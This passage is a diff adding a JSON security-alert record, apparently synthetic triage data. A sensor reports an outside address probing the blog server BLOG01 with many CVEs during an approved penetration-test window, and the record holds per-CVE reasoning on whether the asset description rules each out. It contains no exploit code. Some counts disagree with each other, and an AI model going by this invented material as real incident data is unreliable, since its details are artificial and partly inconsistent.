@@ -1,0 +1,1638 @@
+{
+ "alert": {
+  "sensor": "network",
+  "number": 1,
+  "kind": "exploit",
+  "rule": "Attack on a known weakness",
+  "src": "198.51.100.78",
+  "targets": [
+   "10.10.20.12"
+  ],
+  "port": 80,
+  "account": "",
+  "detail": "198.51.100.78 attacked port 80 (web) of BLOG01 267 times in 14 s: CVE-2017-17562, CVE-2014-6271, CVE-2017-9841 and 129 others. It is not clear whether one of them worked.",
+  "first_seen": "2027-01-19 14:30:00",
+  "last_seen": "2027-01-19 14:30:13",
+  "times": 246,
+  "changed": 1798303727.399223,
+  "urgent": 2,
+  "worked": false,
+  "weaknesses": [
+   "CVE-2009-1151",
+   "CVE-2010-0738",
+   "CVE-2012-1823",
+   "CVE-2013-2251",
+   "CVE-2014-0780",
+   "CVE-2014-3120",
+   "CVE-2014-6271",
+   "CVE-2015-1427",
+   "CVE-2016-3081",
+   "CVE-2016-3088",
+   "CVE-2017-1000486",
+   "CVE-2017-10271",
+   "CVE-2017-12149",
+   "CVE-2017-12615",
+   "CVE-2017-12617",
+   "CVE-2017-15944",
+   "CVE-2017-17562",
+   "CVE-2017-5638",
+   "CVE-2017-9791",
+   "CVE-2017-9822",
+   "CVE-2017-9841",
+   "CVE-2018-11776",
+   "CVE-2018-1273",
+   "CVE-2018-15811",
+   "CVE-2018-15961",
+   "CVE-2018-18325",
+   "CVE-2018-19410",
+   "CVE-2018-20062",
+   "CVE-2018-6961",
+   "CVE-2018-7600",
+   "CVE-2019-10068",
+   "CVE-2019-11043",
+   "CVE-2019-11580",
+   "CVE-2019-12989",
+   "CVE-2019-15107",
+   "CVE-2019-16278",
+   "CVE-2019-16759",
+   "CVE-2019-16920",
+   "CVE-2019-2725",
+   "CVE-2019-3396",
+   "CVE-2019-6340",
+   "CVE-2019-7238",
+   "CVE-2019-7256",
+   "CVE-2019-7481",
+   "CVE-2019-9082",
+   "CVE-2019-9621",
+   "CVE-2019-9670",
+   "CVE-2020-10199",
+   "CVE-2020-11978",
+   "CVE-2020-12641",
+   "CVE-2020-14882",
+   "CVE-2020-14883",
+   "CVE-2020-15415",
+   "CVE-2020-15505",
+   "CVE-2020-16846",
+   "CVE-2020-17463",
+   "CVE-2020-17496",
+   "CVE-2020-17530",
+   "CVE-2020-25213",
+   "CVE-2020-29583",
+   "CVE-2020-3580",
+   "CVE-2020-5902",
+   "CVE-2020-6207",
+   "CVE-2020-6287",
+   "CVE-2020-7961",
+   "CVE-2020-8193",
+   "CVE-2020-8515",
+   "CVE-2020-8657",
+   "CVE-2021-20090",
+   "CVE-2021-21311",
+   "CVE-2021-21975",
+   "CVE-2021-21985",
+   "CVE-2021-22005",
+   "CVE-2021-22017",
+   "CVE-2021-22986",
+   "CVE-2021-26084",
+   "CVE-2021-28799",
+   "CVE-2021-3129",
+   "CVE-2021-3199",
+   "CVE-2021-32030",
+   "CVE-2021-33044",
+   "CVE-2021-33045",
+   "CVE-2021-33766",
+   "CVE-2021-36260",
+   "CVE-2021-37415",
+   "CVE-2021-38647",
+   "CVE-2021-40539",
+   "CVE-2021-40655",
+   "CVE-2021-40870",
+   "CVE-2021-41773",
+   "CVE-2021-42013",
+   "CVE-2021-44515",
+   "CVE-2021-44529",
+   "CVE-2022-1388",
+   "CVE-2022-21587",
+   "CVE-2022-26134",
+   "CVE-2022-26138",
+   "CVE-2022-26352",
+   "CVE-2022-29303",
+   "CVE-2022-29464",
+   "CVE-2022-35914",
+   "CVE-2022-37042",
+   "CVE-2022-40684",
+   "CVE-2022-47986",
+   "CVE-2023-1389",
+   "CVE-2023-20198",
+   "CVE-2023-22515",
+   "CVE-2023-22518",
+   "CVE-2023-22527",
+   "CVE-2023-25914",
+   "CVE-2023-26360",
+   "CVE-2023-27351",
+   "CVE-2023-28432",
+   "CVE-2023-28434",
+   "CVE-2023-29298",
+   "CVE-2023-29357",
+   "CVE-2023-32315",
+   "CVE-2023-34362",
+   "CVE-2023-36844",
+   "CVE-2023-36845",
+   "CVE-2023-38205",
+   "CVE-2023-38950",
+   "CVE-2023-41265",
+   "CVE-2023-42793",
+   "CVE-2023-46747",
+   "CVE-2023-46805",
+   "CVE-2023-47246",
+   "CVE-2023-4966",
+   "CVE-2023-52163",
+   "CVE-2024-0012",
+   "CVE-2024-12987",
+   "CVE-2024-21887"
+  ],
+  "unnumbered": [],
+  "techniques": [
+   "T1190"
+  ],
+  "programs": [
+   "Apache/2.4.68",
+   "Debian",
+   "PHP/8.4.23"
+  ]
+ },
+ "closed_by": null,
+ "reasons": [
+  {
+   "source": "CHG-2050",
+   "text": "CHG-2050, approved, Tue 19 Jan 10:00 to 17:00, asked by Harpreet Gill, computers: BLOG01. Penetration test of the blog. SecureOps tries to break into BLOG01 from 198.51.100.77, with everything they have, and then tells us what they found. They don't touch anything else.",
+   "problems": [
+    "it doesn't mention 198.51.100.78"
+   ]
+  },
+  {
+   "source": "BLOG01",
+   "how": "not there",
+   "text": "BLOG01, 10.10.20.12: The old blog. WordPress 7.0.1 on Apache with PHP, on Debian 13. Nobody has touched it since the summer.",
+   "problems": [
+    "it does not cover this: CVE-2009-1151, phpMyAdmin Remote Code Execution Vulnerability",
+    "it does not cover this: CVE-2010-0738, Red Hat JBoss Authentication Bypass Vulnerability",
+    "it does not cover this: CVE-2013-2251, Apache Struts Improper Input Validation Vulnerability",
+    "it does not cover this: CVE-2014-0780, InduSoft Web Studio NTWebServer Directory Traversal Vulnerability",
+    "it does not cover this: CVE-2014-3120, Elasticsearch Remote Code Execution Vulnerability",
+    "it does not cover this: CVE-2015-1427, Elasticsearch Groovy Scripting Engine Remote Code Execution Vulnerability",
+    "it does not cover this: CVE-2016-3081, Apache Struts Command Injection Vulnerability",
+    "it does not cover this: CVE-2016-3088, Apache ActiveMQ Improper Input Validation Vulnerability",
+    "it does not cover this: CVE-2017-1000486, Primetek Primefaces Remote Code Execution Vulnerability",
+    "it does not cover this: CVE-2017-10271, Oracle Corporation WebLogic Server Remote Code Execution Vulnerability",
+    "it does not cover this: CVE-2017-12149, Red Hat JBoss Application Server Remote Code Execution Vulnerability",
+    "it does not cover this: CVE-2017-12615, Apache Tomcat on Windows Remote Code Execution Vulnerability",
+    "it does not cover this: CVE-2017-12617, Apache Tomcat Remote Code Execution Vulnerability",
+    "it does not cover this: CVE-2017-15944, Palo Alto Networks PAN-OS Remote Code Execution Vulnerability",
+    "it does not cover this: CVE-2017-17562, Embedthis GoAhead Remote Code Execution Vulnerability",
+    "it does not cover this: CVE-2017-5638, Apache Struts Remote Code Execution Vulnerability",
+    "it does not cover this: CVE-2017-9791, Apache Struts 1 Improper Input Validation Vulnerability",
+    "it does not cover this: CVE-2017-9822, DotNetNuke (DNN) Remote Code Execution Vulnerability",
+    "it does not cover this: CVE-2017-9841, PHPUnit Command Injection Vulnerability",
+    "it does not cover this: CVE-2018-11776, Apache Struts Remote Code Execution Vulnerability",
+    "it does not cover this: CVE-2018-1273, VMware Tanzu Spring Data Commons Property Binder Vulnerability",
+    "it does not cover this: CVE-2018-15811, DotNetNuke (DNN) Inadequate Encryption Strength Vulnerability",
+    "it does not cover this: CVE-2018-15961, Adobe ColdFusion Unrestricted File Upload Vulnerability",
+    "it does not cover this: CVE-2018-18325, DotNetNuke (DNN) Inadequate Encryption Strength Vulnerability",
+    "it does not cover this: CVE-2018-19410, Paessler PRTG Network Monitor Local File Inclusion Vulnerability",
+    "it does not cover this: CVE-2018-20062, ThinkPHP \"noneCms\" Remote Code Execution Vulnerability",
+    "it does not cover this: CVE-2018-6961, VMware SD-WAN Edge by VeloCloud Command Injection Vulnerability",
+    "it does not cover this: CVE-2018-7600, Drupal core Remote Code Execution Vulnerability",
+    "it does not cover this: CVE-2019-10068, Kentico Xperience Deserialization of Untrusted Data Vulnerability",
+    "it does not cover this: CVE-2019-11580, Atlassian Crowd and Crowd Data Center Remote Code Execution Vulnerability",
+    "it does not cover this: CVE-2019-12989, Citrix SD-WAN and NetScaler SQL Injection Vulnerability",
+    "it does not cover this: CVE-2019-15107, Webmin Command Injection Vulnerability",
+    "it does not cover this: CVE-2019-16278, Nostromo nhttpd Directory Traversal Vulnerability",
+    "it does not cover this: CVE-2019-16759, vBulletin PHP Module Remote Code Execution Vulnerability",
+    "it does not cover this: CVE-2019-16920, D-Link Multiple Routers Command Injection Vulnerability",
+    "it does not cover this: CVE-2019-2725, Oracle WebLogic Server, Injection",
+    "it does not cover this: CVE-2019-3396, Atlassian Confluence Server and Data Center Server-Side Template Injection Vulnerability",
+    "it does not cover this: CVE-2019-6340, Drupal Core Remote Code Execution Vulnerability",
+    "it does not cover this: CVE-2019-7238, Sonatype Nexus Repository Manager Incorrect Access Control Vulnerability",
+    "it does not cover this: CVE-2019-7256, Nice Linear eMerge E3-Series OS Command Injection Vulnerability",
+    "it does not cover this: CVE-2019-7481, SonicWall SMA100 SQL Injection Vulnerability",
+    "it does not cover this: CVE-2019-9082, ThinkPHP Remote Code Execution Vulnerability",
+    "it does not cover this: CVE-2019-9621, Synacor Zimbra Collaboration Suite (ZCS) Server-Side Request Forgery (SSRF) Vulnerability",
+    "it does not cover this: CVE-2019-9670, Synacor Zimbra Collaboration Suite (ZCS) Improper Restriction of XML External Entity Reference",
+    "it does not cover this: CVE-2020-10199, Sonatype Nexus Repository Remote Code Execution Vulnerability",
+    "it does not cover this: CVE-2020-11978, Apache Airflow Command Injection",
+    "it does not cover this: CVE-2020-12641, Roundcube Webmail Remote Code Execution Vulnerability",
+    "it does not cover this: CVE-2020-14882, Oracle WebLogic Server Remote Code Execution Vulnerability",
+    "it does not cover this: CVE-2020-14883, Oracle WebLogic Server Unspecified Vulnerability",
+    "it does not cover this: CVE-2020-15415, DrayTek Multiple Vigor Routers OS Command Injection Vulnerability",
+    "it does not cover this: CVE-2020-15505, Ivanti MobileIron Multiple Products Remote Code Execution Vulnerability",
+    "it does not cover this: CVE-2020-16846, SaltStack Salt Shell Injection Vulnerability",
+    "it does not cover this: CVE-2020-17463, Fuel CMS SQL Injection Vulnerability",
+    "it does not cover this: CVE-2020-17496, vBulletin PHP Module Remote Code Execution Vulnerability",
+    "it does not cover this: CVE-2020-17530, Apache Struts Remote Code Execution Vulnerability",
+    "it does not cover this: CVE-2020-25213, WordPress File Manager Plugin Remote Code Execution Vulnerability",
+    "it does not cover this: CVE-2020-29583, Zyxel Multiple Products Use of Hard-Coded Credentials Vulnerability",
+    "it does not cover this: CVE-2020-3580, Cisco ASA and FTD Cross-Site Scripting (XSS) Vulnerability",
+    "it does not cover this: CVE-2020-5902, F5 BIG-IP Traffic Management User Interface (TMUI) Remote Code Execution Vulnerability",
+    "it does not cover this: CVE-2020-6207, SAP Solution Manager Missing Authentication for Critical Function Vulnerability",
+    "it does not cover this: CVE-2020-6287, SAP NetWeaver Missing Authentication for Critical Function Vulnerability",
+    "it does not cover this: CVE-2020-7961, Liferay Portal Deserialization of Untrusted Data Vulnerability",
+    "it does not cover this: CVE-2020-8193, Citrix ADC, Gateway, and SD-WAN WANOP Appliance Authorization Bypass Vulnerability",
+    "it does not cover this: CVE-2020-8515, Multiple DrayTek Vigor Routers Web Management Page Vulnerability",
+    "it does not cover this: CVE-2020-8657, EyesOfNetwork Use of Hard-Coded Credentials Vulnerability",
+    "it does not cover this: CVE-2021-20090, Arcadyan Buffalo Firmware Path Traversal Vulnerability",
+    "it does not cover this: CVE-2021-21311, Adminer Server-Side Request Forgery Vulnerability",
+    "it does not cover this: CVE-2021-21975, VMware Server Side Request Forgery in vRealize Operations Manager API",
+    "it does not cover this: CVE-2021-21985, VMware vCenter Server Improper Input Validation Vulnerability",
+    "it does not cover this: CVE-2021-22005, VMware vCenter Server File Upload Vulnerability",
+    "it does not cover this: CVE-2021-22017, VMware vCenter Server Improper Access Control",
+    "it does not cover this: CVE-2021-22986, F5 BIG-IP and BIG-IQ Centralized Management iControl REST Remote Code Execution Vulnerability",
+    "it does not cover this: CVE-2021-26084, Atlassian Confluence Server and Data Center Object-Graph Navigation Language (OGNL) Injection Vulnerability",
+    "it does not cover this: CVE-2021-28799, QNAP NAS Improper Authorization Vulnerability",
+    "it does not cover this: CVE-2021-3129, Laravel Ignition File Upload Vulnerability",
+    "it does not cover this: CVE-2021-3199, ONLYOFFICE Docs Server Path Traversal Vulnerability",
+    "it does not cover this: CVE-2021-32030, ASUS Routers Improper Authentication Vulnerability",
+    "it does not cover this: CVE-2021-33044, Dahua IP Camera Authentication Bypass Vulnerability",
+    "it does not cover this: CVE-2021-33045, Dahua IP Camera Authentication Bypass Vulnerability",
+    "it does not cover this: CVE-2021-33766, Microsoft Exchange Server Information Disclosure",
+    "it does not cover this: CVE-2021-36260, Hikvision Improper Input Validation",
+    "it does not cover this: CVE-2021-37415, Zoho ManageEngine ServiceDesk Authentication Bypass Vulnerability",
+    "it does not cover this: CVE-2021-38647, Microsoft Open Management Infrastructure (OMI) Remote Code Execution Vulnerability",
+    "it does not cover this: CVE-2021-40539, Zoho ManageEngine ADSelfService Plus Authentication Bypass Vulnerability",
+    "it does not cover this: CVE-2021-40655, D-Link DIR-605 Router Information Disclosure Vulnerability",
+    "it does not cover this: CVE-2021-40870, Aviatrix Controller Unrestricted Upload of File",
+    "it does not cover this: CVE-2021-44515, Zoho Desktop Central Authentication Bypass Vulnerability",
+    "it does not cover this: CVE-2021-44529, Ivanti Endpoint Manager Cloud Service Appliance (EPM CSA) Code Injection Vulnerability",
+    "it does not cover this: CVE-2022-1388, F5 BIG-IP Missing Authentication Vulnerability",
+    "it does not cover this: CVE-2022-21587, Oracle E-Business Suite Unspecified Vulnerability",
+    "it does not cover this: CVE-2022-26134, Atlassian Confluence Server and Data Center Remote Code Execution Vulnerability",
+    "it does not cover this: CVE-2022-26138, Atlassian Questions For Confluence App Hard-coded Credentials Vulnerability",
+    "it does not cover this: CVE-2022-26352, dotCMS Unrestricted Upload of File Vulnerability",
+    "it does not cover this: CVE-2022-29303, SolarView Compact Command Injection Vulnerability",
+    "it does not cover this: CVE-2022-29464, WSO2 Multiple Products Unrestrictive Upload of File Vulnerability",
+    "it does not cover this: CVE-2022-35914, Teclib GLPI Remote Code Execution Vulnerability",
+    "it does not cover this: CVE-2022-37042, Synacor Zimbra Collaboration Suite (ZCS) Authentication Bypass Vulnerability",
+    "it does not cover this: CVE-2022-40684, Fortinet Multiple Products Authentication Bypass Vulnerability",
+    "it does not cover this: CVE-2022-47986, IBM Aspera Faspex Code Execution Vulnerability",
+    "it does not cover this: CVE-2023-1389, TP-Link Archer AX-21 Command Injection Vulnerability",
+    "it does not cover this: CVE-2023-20198, Cisco IOS XE Web UI Privilege Escalation Vulnerability",
+    "it does not cover this: CVE-2023-22515, Atlassian Confluence Data Center and Server Broken Access Control Vulnerability",
+    "it does not cover this: CVE-2023-22518, Atlassian Confluence Data Center and Server Improper Authorization Vulnerability",
+    "it does not cover this: CVE-2023-22527, Atlassian Confluence Data Center and Server Template Injection Vulnerability",
+    "it does not cover this: CVE-2023-25914, Danfoss AK-SM 800A Series Path Traversal Vulnerability",
+    "it does not cover this: CVE-2023-26360, Adobe ColdFusion Deserialization of Untrusted Data Vulnerability",
+    "it does not cover this: CVE-2023-27351, PaperCut NG/MF Improper Authentication Vulnerability",
+    "it does not cover this: CVE-2023-28432, MinIO Information Disclosure Vulnerability",
+    "it does not cover this: CVE-2023-28434, MinIO Security Feature Bypass Vulnerability",
+    "it does not cover this: CVE-2023-29298, Adobe ColdFusion Improper Access Control Vulnerability",
+    "it does not cover this: CVE-2023-29357, Microsoft SharePoint Server Privilege Escalation Vulnerability",
+    "it does not cover this: CVE-2023-32315, Ignite Realtime Openfire Path Traversal Vulnerability",
+    "it does not cover this: CVE-2023-34362, Progress MOVEit Transfer SQL Injection Vulnerability",
+    "it does not cover this: CVE-2023-36844, Juniper Junos OS EX Series PHP External Variable Modification Vulnerability",
+    "it does not cover this: CVE-2023-36845, Juniper Junos OS EX Series and SRX Series PHP External Variable Modification Vulnerability",
+    "it does not cover this: CVE-2023-38205, Adobe ColdFusion Improper Access Control Vulnerability",
+    "it does not cover this: CVE-2023-38950, ZKTeco BioTime Path Traversal Vulnerability",
+    "it does not cover this: CVE-2023-41265, Qlik Sense HTTP Tunneling Vulnerability",
+    "it does not cover this: CVE-2023-42793, JetBrains TeamCity Authentication Bypass Vulnerability",
+    "it does not cover this: CVE-2023-46747, F5 BIG-IP Configuration Utility Authentication Bypass Vulnerability",
+    "it does not cover this: CVE-2023-46805, Ivanti Connect Secure and Policy Secure Authentication Bypass Vulnerability",
+    "it does not cover this: CVE-2023-47246, SysAid Server Path Traversal Vulnerability",
+    "it does not cover this: CVE-2023-4966, Citrix NetScaler ADC and NetScaler Gateway Buffer Overflow Vulnerability",
+    "it does not cover this: CVE-2023-52163, Digiever DS-2105 Pro Missing Authorization Vulnerability",
+    "it does not cover this: CVE-2024-0012, Palo Alto Networks PAN-OS Management Interface Authentication Bypass Vulnerability",
+    "it does not cover this: CVE-2024-12987, DrayTek Vigor Routers OS Command Injection Vulnerability",
+    "it does not cover this: CVE-2024-21887, Ivanti Connect Secure and Policy Secure Command Injection Vulnerability"
+   ],
+   "there": [],
+   "covered": {
+    "CVE-2009-1151, phpMyAdmin Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2010-0738, Red Hat JBoss Authentication Bypass Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2012-1823, PHP-CGI Query String Parameter Vulnerability": {
+     "quote": "",
+     "because": "it runs php 8.4.23, and only the versions before 5.3.12 and 5.4 to before 5.4.2 have the weakness",
+     "covered": true
+    },
+    "CVE-2013-2251, Apache Struts Improper Input Validation Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2014-0780, InduSoft Web Studio NTWebServer Directory Traversal Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2014-3120, Elasticsearch Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2014-6271, GNU Bourne-Again Shell (Bash) Arbitrary Code Execution Vulnerability": {
+     "quote": "",
+     "because": "the system there brings Bash 5.2, OpenSSL 3.5, and only up to 4.3 has the weakness",
+     "covered": true
+    },
+    "CVE-2015-1427, Elasticsearch Groovy Scripting Engine Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2016-3081, Apache Struts Command Injection Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2016-3088, Apache ActiveMQ Improper Input Validation Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2017-1000486, Primetek Primefaces Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2017-10271, Oracle Corporation WebLogic Server Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2017-12149, Red Hat JBoss Application Server Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2017-12615, Apache Tomcat on Windows Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2017-12617, Apache Tomcat Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2017-15944, Palo Alto Networks PAN-OS Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2017-17562, Embedthis GoAhead Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2017-5638, Apache Struts Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2017-9791, Apache Struts 1 Improper Input Validation Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2017-9822, DotNetNuke (DNN) Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2017-9841, PHPUnit Command Injection Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2018-11776, Apache Struts Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2018-1273, VMware Tanzu Spring Data Commons Property Binder Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2018-15811, DotNetNuke (DNN) Inadequate Encryption Strength Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2018-15961, Adobe ColdFusion Unrestricted File Upload Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2018-18325, DotNetNuke (DNN) Inadequate Encryption Strength Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2018-19410, Paessler PRTG Network Monitor Local File Inclusion Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2018-20062, ThinkPHP \"noneCms\" Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2018-6961, VMware SD-WAN Edge by VeloCloud Command Injection Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2018-7600, Drupal core Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2019-10068, Kentico Xperience Deserialization of Untrusted Data Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2019-11043, PHP FastCGI Process Manager (FPM) Buffer Overflow Vulnerability": {
+     "quote": "",
+     "because": "it runs PHP 8.4.23, and only the versions 7.1 to before 7.1.33, 7.2 to before 7.2.24 and 7.3 to before 7.3.11 have the weakness",
+     "covered": true
+    },
+    "CVE-2019-11580, Atlassian Crowd and Crowd Data Center Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2019-12989, Citrix SD-WAN and NetScaler SQL Injection Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2019-15107, Webmin Command Injection Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2019-16278, Nostromo nhttpd Directory Traversal Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2019-16759, vBulletin PHP Module Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2019-16920, D-Link Multiple Routers Command Injection Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2019-2725, Oracle WebLogic Server, Injection": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2019-3396, Atlassian Confluence Server and Data Center Server-Side Template Injection Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2019-6340, Drupal Core Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2019-7238, Sonatype Nexus Repository Manager Incorrect Access Control Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2019-7256, Nice Linear eMerge E3-Series OS Command Injection Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2019-7481, SonicWall SMA100 SQL Injection Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2019-9082, ThinkPHP Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2019-9621, Synacor Zimbra Collaboration Suite (ZCS) Server-Side Request Forgery (SSRF) Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2019-9670, Synacor Zimbra Collaboration Suite (ZCS) Improper Restriction of XML External Entity Reference": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2020-10199, Sonatype Nexus Repository Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2020-11978, Apache Airflow Command Injection": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2020-12641, Roundcube Webmail Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2020-14882, Oracle WebLogic Server Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2020-14883, Oracle WebLogic Server Unspecified Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2020-15415, DrayTek Multiple Vigor Routers OS Command Injection Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2020-15505, Ivanti MobileIron Multiple Products Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2020-16846, SaltStack Salt Shell Injection Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2020-17463, Fuel CMS SQL Injection Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2020-17496, vBulletin PHP Module Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2020-17530, Apache Struts Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2020-25213, WordPress File Manager Plugin Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say which extensions WordPress has there",
+     "covered": false
+    },
+    "CVE-2020-29583, Zyxel Multiple Products Use of Hard-Coded Credentials Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2020-3580, Cisco ASA and FTD Cross-Site Scripting (XSS) Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2020-5902, F5 BIG-IP Traffic Management User Interface (TMUI) Remote Code Execution Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2020-6207, SAP Solution Manager Missing Authentication for Critical Function Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2020-6287, SAP NetWeaver Missing Authentication for Critical Function Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2020-7961, Liferay Portal Deserialization of Untrusted Data Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2020-8193, Citrix ADC, Gateway, and SD-WAN WANOP Appliance Authorization Bypass Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2020-8515, Multiple DrayTek Vigor Routers Web Management Page Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2020-8657, EyesOfNetwork Use of Hard-Coded Credentials Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2021-20090, Arcadyan Buffalo Firmware Path Traversal Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2021-21311, Adminer Server-Side Request Forgery Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2021-21975, VMware Server Side Request Forgery in vRealize Operations Manager API": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2021-21985, VMware vCenter Server Improper Input Validation Vulnerability": {
+     "quote": "",
+     "because": "the text doesn't say that nothing else runs there",
+     "covered": false
+    },
+    "CVE-2021-22005, VMware vCenter Server File Upload Vulnerability": {
+     "quote": "",
